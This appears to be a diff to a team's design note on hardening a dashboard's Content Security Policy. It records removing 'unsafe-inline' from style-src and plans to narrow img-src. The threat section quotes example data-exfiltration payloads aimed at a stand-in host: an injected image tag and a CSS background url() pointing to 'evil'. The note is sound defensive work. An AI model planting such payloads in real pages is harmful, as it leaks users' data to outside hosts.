@@ -1,6 +1,6 @@
 # Dashboard CSP: what is open, why, and how to close it
 
-Owner: C2 (render.yaml, apps/web). Origin: C4's nit on #967. Docs only: this changes no header.
+Owner: C2 (render.yaml, apps/web). Origin: C4's nit on #967. Step 1 below is done: `'unsafe-inline'` is gone from `levyrail-web`.
 
 ## Where we are
 
@@ -9,7 +9,7 @@ Owner: C2 (render.yaml, apps/web). Origin: C4's nit on #967. Docs only: this cha
 ```
 default-src 'self'; script-src 'self' https://challenges.cloudflare.com;
 frame-src https://challenges.cloudflare.com; connect-src 'self';
-img-src 'self' data: https:; style-src 'self' 'unsafe-inline'; base-uri 'none';
+img-src 'self' data: https:; style-src 'self'; base-uri 'none';
 form-action 'self'; object-src 'none'; frame-ancestors 'none'
 ```
 
@@ -18,19 +18,19 @@ strict (`img-src 'self'`, `style-src 'self'`) and is not part of this list. The 
 `levyrail-landing` service in `render.yaml` still has `style-src 'unsafe-inline'`; it goes away with
 the Render clean-up in `docs/runbook/landing-cloudflare-pages.md` §G, so it is not worth a header change.
 
-Two directives are wider than we would like on the dashboard:
+One directive is still wider than we would like on the dashboard (`style-src` was the other; see step 1):
 
-| Directive                   | Why it is open today                                                                                                                                                                                                                                       | What it allows                                                                                                 |
-| --------------------------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------------- |
-| `img-src https:`            | The white-label client report shows the agency's own logo (`logo_url`, F3 §3). The API stores only `https` URLs of at most 500 characters.                                                                                                                 | A GET to any https host, with the URL chosen by whoever can write markup that reaches an image or CSS `url()`. |
-| `style-src 'unsafe-inline'` | Possibly the React `style` props (`ClientReport.tsx` sets `--accent`; `WalletEditor.tsx` sets `display: block`). **Not proven**: React applies `style` props through the CSSOM, which CSP does not block, so this may be left over from the first version. | Inline `<style>` blocks and `style=""` attributes in markup.                                                   |
+| Directive        | Why it is open today                                                                                                                       | What it allows                                                                                                 |
+| ---------------- | ------------------------------------------------------------------------------------------------------------------------------------------ | -------------------------------------------------------------------------------------------------------------- |
+| `img-src https:` | The white-label client report shows the agency's own logo (`logo_url`, F3 §3). The API stores only `https` URLs of at most 500 characters. | A GET to any https host, with the URL chosen by whoever can write markup that reaches an image or CSS `url()`. |
 
-## The one risk they make together
+## The risk that is left
 
-Each directive alone is a small risk. An injected `<img src="https://evil/?x">` needs only
-`img-src https:`; the CSS path (`background:url(https://evil/?x)`, which can send attribute values
-chosen by CSS selectors) needs both. So **if** an attacker ever gets HTML or CSS injected into a
-dashboard page, data can leave to a host we do not control. `connect-src 'self'` and `script-src` do not stop that.
+While `style-src` allowed `'unsafe-inline'`, injected CSS (`background:url(https://evil/?x)`, which can
+send attribute values chosen by CSS selectors) could also leave through `img-src https:`. That path
+is closed. An injected `<img src="https://evil/?x">` still needs only `img-src https:`. So **if** an
+attacker ever gets HTML injected into a dashboard page, data can leave to a host we do not control.
+`connect-src 'self'` and `script-src` do not stop that.
 
 There is no known injection path today: `apps/web/src` has no `dangerouslySetInnerHTML`; React
 escapes text; `accent_color` is validated as `#rrggbb` (API and web); `logo_url` is validated as an
@@ -39,15 +39,16 @@ defence in depth, not a bug.
 
 ## How to close it (in this order, each step its own small PR)
 
-1. **Find out whether `'unsafe-inline'` is needed at all.** Build `apps/web` and serve `dist` with
-   the CSP above minus `'unsafe-inline'`. Click through the screens (sign-in, actions, policy,
-   wallet, report with and without branding) and read the browser console for "Refused to apply
-   inline style". This needs no staging, only a local static server that sends the header.
-   - Console clean: remove `'unsafe-inline'` from `render.yaml`, and add an exact `style-src`
-     assertion to `infra/test/render-blueprint.test.ts`. Today it pins `img-src`, `script-src`,
-     `frame-src`, `connect-src` and `default-src` exactly, so nothing fails if `style-src` changes.
-   - Something refused: replace that `style` prop with a class, or a CSS variable set through a
-     class, and repeat.
+1. **Done: `'unsafe-inline'` was not needed.** The built `apps/web` was served with the CSP above and
+   loaded in Chromium: no "Refused to apply inline style" from the app. React 19 applies every
+   `style` prop through the CSSOM (`style.setProperty` / `style[name] =` in the bundle; there is no
+   `setAttribute("style")`, no `<style>` and no `dangerouslySetInnerHTML` in `apps/web/src`), and a
+   CSP does not block the CSSOM. Only `ClientReport.tsx` (`--accent`) and `WalletEditor.tsx`
+   (`display: block`) use `style` props. `render.yaml` now sends `style-src 'self'` and
+   `infra/test/render-blueprint.test.ts` pins it exactly. What this test did not cover: the signed-in
+   screens with real data and the Turnstile widget (Cloudflare lists only `script-src` and
+   `frame-src` for it, and it runs in its own iframe). Check the browser console once on staging after
+   the next Blueprint sync, and revert the one line if something is refused.
    - Do not reach for a nonce or a hash: a static site has no per-response nonce, and hashes change
      on every build.
 2. **Narrow `img-src` only after step 1.** Browsers enforce every CSP header they receive, so a
